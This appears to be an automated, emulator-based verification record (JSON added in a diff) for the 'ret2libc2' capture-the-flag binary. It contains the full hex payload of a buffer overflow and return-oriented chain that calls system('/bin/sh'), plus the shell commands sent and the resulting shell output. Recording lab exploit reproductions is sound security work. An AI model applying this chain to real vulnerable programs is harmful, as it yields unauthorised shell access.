@@ -1,0 +1,104 @@
+{
+  "case": "ret2libc2",
+  "result": "PASS",
+  "target": "ret2libc2/ret2libc2",
+  "target_sha256_before": "dbad0d8698945060f287b6ffc685c6bb9802a6da04064e22af94771fad08b238",
+  "target_sha256_after": "dbad0d8698945060f287b6ffc685c6bb9802a6da04064e22af94771fad08b238",
+  "target_unchanged": true,
+  "payload_len": 136,
+  "payload_sha256": "de10eaa54c9cfe42b0a6c6b6558890a69fb444461ffc52854f5a2cbae3cdf5bc",
+  "payload_hex": "61616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161608404083d84040880a0040890840408efbeadde80a00408",
+  "stdin_chunks_hex": [
+    "61616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161616161608404083d84040880a0040890840408efbeadde80a004080a",
+    "2f62696e2f73680a",
+    "6563686f20524f505f524550524f5f4f4b5f726574326c696263320a",
+    "7077640a",
+    "6563686f20242828362a3729290a",
+    "657869740a"
+  ],
+  "emulator": "Qiling 1.4.6 / Unicorn 2.1.4, x86_32 user mode; guest libc 2.27 (Ubuntu GLIBC 2.27-3ubuntu1)",
+  "run_status": "guest_exit(0)",
+  "error": null,
+  "elapsed_seconds": 0.388,
+  "emulator_shims": [],
+  "checks": {
+    "marker_echoed": true,
+    "arithmetic_42_returned": true,
+    "pwd_root_returned": true,
+    "status": "guest_exit(0)",
+    "error": null
+  },
+  "traced_events": [
+    {
+      "event": "gets@plt entered",
+      "call_number": 1,
+      "address": "0x08048460",
+      "registers": {
+        "eip": 134513760,
+        "esp": 2146684284,
+        "ebp": 2146684424,
+        "eax": 2146684316,
+        "ebx": 0,
+        "ecx": 19,
+        "edx": 2417866896
+      },
+      "return_address": "0x80486bf",
+      "argument_pointer": "0x7ff3cd9c",
+      "called_from_main": true
+    },
+    {
+      "event": "gets@plt entered",
+      "call_number": 2,
+      "address": "0x08048460",
+      "registers": {
+        "eip": 134513760,
+        "esp": 2146684432,
+        "ebp": 1633771873,
+        "eax": 0,
+        "ebx": 0,
+        "ecx": 2417862080,
+        "edx": 2417866908
+      },
+      "return_address": "0x804843d",
+      "argument_pointer": "0x804a080",
+      "called_from_main": false
+    },
+    {
+      "event": "stack-balancing gadget entered",
+      "address": "0x0804843d",
+      "instruction": "pop ebx; ret",
+      "registers": {
+        "eip": 134513725,
+        "esp": 2146684436,
+        "ebp": 1633771873,
+        "eax": 134520960,
+        "ebx": 0,
+        "ecx": 2417862080,
+        "edx": 2417866908
+      },
+      "stack_words_to_pop": [
+        "0x804a080",
+        "0x8048490"
+      ]
+    },
+    {
+      "event": "system@plt entered via ret",
+      "address": "0x08048490",
+      "registers": {
+        "eip": 134513808,
+        "esp": 2146684444,
+        "ebp": 1633771873,
+        "eax": 134520960,
+        "ebx": 134520960,
+        "ecx": 2417862080,
+        "edx": 2417866908
+      },
+      "dword_esp_return_slot": "0xdeadbeef",
+      "dword_esp_plus_4_argument": "0x804a080",
+      "argument_string": "/bin/sh",
+      "buf2_bytes": "2f62696e2f736800",
+      "system_got": "0x8048496"
+    }
+  ],
+  "raw_output_latin1": "Something surprise here, but I don't think it will work.\nWhat do you think ?/bin/sh: 0: can't access tty; job control turned off\n$ ROP_REPRO_OK_ret2libc2\n$ /\n$ 42\n$ "
+}
